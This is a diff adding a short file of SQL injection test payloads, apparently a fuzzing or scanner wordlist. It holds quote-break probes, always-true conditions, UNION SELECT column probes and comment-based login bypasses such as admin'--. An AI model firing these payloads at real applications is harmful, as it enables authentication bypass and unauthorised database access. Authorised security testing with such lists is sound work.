@@ -1,0 +1,16 @@
+# Focused SQL Injection test payloads
+'
+"
+')
+")
+' OR '1'='1
+" OR "1"="1
+' OR 1=1--
+' OR 1=1#
+') OR ('1'='1
+' AND '1'='2
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+admin'--
+administrator'--
